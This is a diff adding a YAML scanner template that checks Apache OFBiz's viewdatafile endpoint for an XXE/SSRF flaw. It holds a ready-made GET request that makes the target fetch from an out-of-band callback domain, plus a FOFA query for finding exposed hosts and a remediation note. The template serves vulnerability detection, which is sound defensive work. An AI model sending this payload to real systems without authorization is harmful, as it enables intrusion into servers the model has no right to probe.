@@ -1,0 +1,64 @@
+Id:
+VulnIde: 'vuln-Tss-0573-2'
+Name: 'apache-OFBiz-viewdatafile-XXE'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/webtools/control/viewdatafile?DEFINITION_LOCATION=http%3A%2F%2F$oobDomain&DEFINITION_IS_URL=on&DEFINITION_NAME=&DATAFILE_LOCATION=http%3A%2F%2F$oobDomain&DATAFILE_IS_URL=on&DATAFILE_SAVE=123&ENTITYXML_FILE_SAVE=&USERNAME=&PASSWORD=s&requirePasswordChange=Y'
+    Headers: |-
+      matchers: 
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: oob
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: ''
+    OobWaitMs: 10000
+TestDepth: single-domain
+Verification: unverified
+Confidence: 60
+Author: TestSecScan
+CweId: 'CWE-74'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】id: apache-OFBiz-viewdatafile-XXE
+
+  info:
+  name: apache-OFBiz-viewdatafile-XXE
+  author: rain
+  severity: high
+  metadata:
+  fofa-query: body="Apache OFBiz"
+
+  http:
+  - raw:
+  - |
+  GET /webtools/control/viewdatafile?DEFINITION_LOCATION=http%3A%2F%2F{{interactsh-url}}&DEFINITION_IS_URL=on&DEFINITION_NAME=&DATAFILE_LOCATION=http%3A%2F%2F{{interactsh-url}}&DATAFILE_IS_URL=on&DATAFILE_SAVE=123&ENTITYXML_FILE_SAVE=&USERNAME=&PASSWORD=s&requirePasswordChange=Y HTTP/1.1
+  Host: {{Hostname}}
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/112.0.0.0 Safari/537.36
+  Accept-Encoding: gzip, deflate
+  Accept: */*
+  Connection: close
+
+  matchers:
+  - type: word
+  part: interactsh_protocol # Confirms the DNS Interaction
+  words:
+  - "dns"
+  【判定依据（反连 OOB）】payload 里的反连域名已替换为引擎变量 `$oobDomain`，只要目标真的发起了外连，反连平台就会留下 DNS 命中——这是代码/命令真的执行了的硬证据，不需要回显。
+  【使用前提】任务里必须配置了反连平台；未配置时 `$oobDomain` 为空串，payload 里的域名会变成空域名（无害），本模版判否。
+  【原语料域名】语料使用占位域名（已替换）
+  【语料来源】xsssql（xsssql/aid-6478）
+Solution: |-
+  禁止把不可信输入交给代码/命令/表达式执行（反序列化、OGNL/SpEL、JNDI 等）；升级受影响组件；在出口侧限制服务器主动外连（可显著降低此类漏洞的可利用性）。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'https://github.com/dontian122/POC'
+PocType: yaml
+PocNum: 1
+Hash: ""
